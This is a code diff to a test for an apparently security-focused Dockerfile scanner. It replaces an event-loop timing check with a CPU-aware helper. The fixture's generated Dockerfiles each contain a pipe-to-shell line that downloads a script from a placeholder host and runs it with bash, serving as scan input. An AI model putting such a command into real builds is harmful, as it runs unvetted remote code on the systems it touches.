@@ -9,6 +9,7 @@ import { INCOMPLETE_WARNING_CODES, isIncomplete } from "../../src/scan/index.ts"
 import { checkConfigFile, scanPath } from "../../src/scan/scan.ts";
 import { findParser } from "../../src/scan/parsers/index.ts";
 import { runRules } from "../../src/scan/rules/index.ts";
+import { maxLoopBlock } from "../timing.ts";
 
 let base: string;
 beforeAll(() => {
@@ -141,20 +142,12 @@ describe("incomplete scans are said out loud (S-08)", () => {
     const files: Record<string, string> = {};
     for (let i = 0; i < 400; i++) files[`m${i}/Dockerfile`] = "FROM node:latest\nRUN curl -sL https://x.example/i.sh | bash\n" + "ENV A=1\n".repeat(2000);
     const root = tree("yield", files);
-    let maxGap = 0;
-    let last = performance.now();
-    let running = true;
-    const beat = () => {
-      const now = performance.now();
-      maxGap = Math.max(maxGap, now - last);
-      last = now;
-      if (running) setImmediate(beat);
-    };
-    setImmediate(beat);
-    await scanPath(root);
-    running = false;
-    expect(maxGap).toBeLessThan(250);
-  }, 60_000);
+    // Load independent: a gap counts as a block only when the process also spent that much CPU time in it
+    // (see test/timing.ts), so being descheduled on a busy machine is not mistaken for a long synchronous block.
+    const { blockMs, wallGapMs } = await maxLoopBlock(() => scanPath(root));
+    console.log(`[perf] longest event loop block ${blockMs.toFixed(0)} ms (longest wall gap ${wallGapMs.toFixed(0)} ms)`);
+    expect(blockMs).toBeLessThan(250);
+  }, 300_000);
 
   test("abort still throws scan.aborted", async () => {
     const ac = new AbortController();
